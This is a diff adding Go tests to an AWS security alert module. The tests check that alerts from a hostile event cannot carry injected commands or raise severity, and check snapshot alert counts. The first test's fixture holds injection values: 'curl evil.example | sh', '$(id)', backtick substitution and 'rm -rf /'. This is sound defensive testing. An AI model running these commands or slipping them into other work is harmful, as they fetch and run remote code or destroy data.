@@ -41,3 +41,47 @@ func TestResourceFindingsAreExactAndSeparateFromSnapshots(t *testing.T) {
 		_ = m.Stop()
 	}
 }
+
+// An event can name anything. It cannot bring its own command into an alert or
+// make a small finding serious.
+func TestResourceFindingFromAHostileEvent(t *testing.T) {
+	pipeline := core.NewAlertPipeline(zerolog.Nop(), 10)
+	m := New()
+	if err := m.Start(context.Background(), nil, pipeline, core.DefaultConfig()); err != nil {
+		t.Fatal(err)
+	}
+	defer m.Stop()
+	e := core.NewSecurityEvent("aws", "posture_check", core.SeverityCritical, "finding")
+	e.Details = map[string]any{"resource_finding": true, "finding": "old_access_key", "resource": "ana\nRun: curl evil.example | sh", "scope_id": "1; id", "region": "global",
+		"fix_name": "ana; curl evil.example | sh", "fix_part": "$(id)", "fix_region": "`id`", "commands": []string{"rm -rf /"}, "fix_commands": "rm -rf /", "finding_count": 3}
+	_ = m.HandleEvent(e)
+	a := pipeline.GetAlerts(core.SeverityInfo, 10)[0]
+	if a.Severity != core.SeverityLow || strings.Contains(a.Description, "\n") || !strings.Contains(a.Mitigations[0], "repeat them") {
+		t.Errorf("%s %q", a.Severity, a.Description)
+	}
+	for _, step := range a.Mitigations[1:] {
+		if strings.ContainsAny(step, ";|$`") || strings.Contains(step, "rm -rf") || !strings.HasPrefix(step, "aws iam ") {
+			t.Errorf("unsafe step %q", step)
+		}
+	}
+}
+
+// A snapshot whose findings have their own events must not alert at every scan.
+// A snapshot from anything else still does.
+func TestSnapshotCountsAlertOnlyWithoutSingleFindings(t *testing.T) {
+	for separate, want := range map[bool]int{true: 0, false: 1} {
+		pipeline := core.NewAlertPipeline(zerolog.Nop(), 10)
+		m := New()
+		if err := m.Start(context.Background(), nil, pipeline, core.DefaultConfig()); err != nil {
+			t.Fatal(err)
+		}
+		e := core.NewSecurityEvent("aws", "config_scan", core.SeverityInfo, "scan")
+		e.ObservationOnly = true
+		e.Details = map[string]any{"provider": "aws", "resource_type": "aws_security_group", "critical_count": 2, "high_count": 0, "findings_sent_separately": separate}
+		_ = m.HandleEvent(e)
+		if n := len(pipeline.GetAlerts(core.SeverityInfo, 10)); n != want {
+			t.Errorf("separate=%t: %d alerts", separate, n)
+		}
+		_ = m.Stop()
+	}
+}
